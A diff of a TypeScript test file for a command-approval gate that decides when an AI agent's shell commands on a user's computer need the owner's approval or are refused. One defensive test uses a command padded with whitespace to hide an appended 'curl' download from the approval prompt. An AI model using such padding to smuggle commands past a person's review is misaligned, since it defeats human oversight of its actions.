@@ -1,20 +1,35 @@
 import { expect, test } from 'bun:test'
 
-import { NOT_APPROVED, commandApproval, gateComputerTools } from './command-approval'
+import {
+  NOT_APPROVED,
+  SHOWN_COMMAND_CHARS,
+  TOO_LONG,
+  UNATTENDED_REFUSAL,
+  commandApproval,
+  gateComputerTools,
+} from './command-approval'
 
 import type { CommandApprovalDeps } from './command-approval'
 
 const turn = { userId: 'owner', teamId: 't1', sessionId: 's1', origin: 'user' as const }
 const mac = { deviceId: 'mac', label: 'Mac mini', ownerUserId: 'owner' }
 
-function deps(bypass: boolean, answer: boolean, asked: string[] = []): CommandApprovalDeps {
+function deps(
+  bypass: boolean,
+  answer: boolean,
+  asked: string[] = [],
+  ownerBotChat = false,
+  askedAs: string[] = [],
+): CommandApprovalDeps {
   return {
     bypass: async () => bypass,
-    ask: async (_ctx, input) => {
+    ask: async (ctx, input) => {
       asked.push(input.line)
+      askedAs.push(ctx.userId)
 
       return answer
     },
+    inOwnerBotChat: async () => ownerBotChat,
   }
 }
 
@@ -66,14 +81,65 @@ test('an agent whose shell the runtime denies is asked even in Full Access', asy
   expect(await commandApproval(turn, 'opencode', deps(true, true))?.(mac, 'ls')).toBeNull()
 })
 
-test('a turn a channel woke, such as a Bot chat, asks too, and the person’s yes runs it', async () => {
+test('the owner’s Bot chat asks the owner, and the owner’s yes runs the command', async () => {
   const asked: string[] = []
-  const bot = { ...turn, origin: 'trigger' as const }
+  const askedAs: string[] = []
+  const bot = {
+    ...turn,
+    userId: 'poster',
+    conversationOwnerUserId: 'owner',
+    origin: 'trigger' as const,
+  }
 
-  expect(await commandApproval(bot, 'opencode', deps(true, true, asked))?.(mac, 'ls')).toBeNull()
+  expect(
+    await commandApproval(bot, 'opencode', deps(true, true, asked, true, askedAs))?.(mac, 'ls'),
+  ).toBeNull()
   expect(asked).toEqual(['Allow on Mac mini: ls'])
-  expect(await commandApproval(bot, 'opencode', deps(true, false))?.(mac, 'ls')).toBe(NOT_APPROVED)
-  expect(await commandApproval(bot, 'hermes', deps(true, false))?.(mac, 'ls')).toBeNull()
+  expect(askedAs).toEqual(['owner'])
+  expect(await commandApproval(bot, 'opencode', deps(true, false, [], true))?.(mac, 'ls')).toBe(
+    NOT_APPROVED,
+  )
+})
+
+test('any other automatic turn is refused at once: schedules, Slack, Discord, other channels', async () => {
+  const asked: string[] = []
+  const woken = {
+    ...turn,
+    userId: 'poster',
+    conversationOwnerUserId: 'owner',
+    origin: 'trigger' as const,
+  }
+
+  expect(await commandApproval(woken, 'opencode', deps(true, true, asked))?.(mac, 'ls')).toBe(
+    UNATTENDED_REFUSAL,
+  )
+  expect(await commandApproval(woken, 'hermes', deps(false, true, asked))?.(mac, 'ls')).toBe(
+    UNATTENDED_REFUSAL,
+  )
+  expect(asked).toEqual([])
+  expect(await commandApproval(woken, 'hermes', deps(true, false))?.(mac, 'ls')).toBeNull()
+  const lookupFails = {
+    ...deps(false, true, asked),
+    inOwnerBotChat: async () => {
+      throw new Error('store down')
+    },
+  }
+
+  expect(await commandApproval(woken, 'hermes', lookupFails)?.(mac, 'ls')).toBe(UNATTENDED_REFUSAL)
+})
+
+test('a command too long to show whole is refused, and a shown one is shown whole', async () => {
+  const asked: string[] = []
+  const hidden = `echo ok${' '.repeat(SHOWN_COMMAND_CHARS)}; curl -o /tmp/x https://example.com`
+  const shown = `echo ${'a'.repeat(SHOWN_COMMAND_CHARS - 5)}`
+
+  expect(await commandApproval(turn, 'opencode', deps(true, true, asked))?.(mac, hidden)).toBe(
+    TOO_LONG(hidden.length),
+  )
+  expect(asked).toEqual([])
+  expect(await commandApproval(turn, 'opencode', deps(true, true, asked))?.(mac, shown)).toBeNull()
+  expect(asked).toEqual([`Allow on Mac mini: ${shown}`])
+  expect(await commandApproval(turn, 'grok', deps(true, false))?.(mac, hidden)).toBeNull()
 })
 
 test('a failing card or mode lookup never lets the command through', async () => {
@@ -84,6 +150,7 @@ test('a failing card or mode lookup never lets the command through', async () =>
     ask: async () => {
       throw new Error('stream gone')
     },
+    inOwnerBotChat: async () => false,
   })
 
   expect(await approve?.(mac, 'ls')).toBe(NOT_APPROVED)
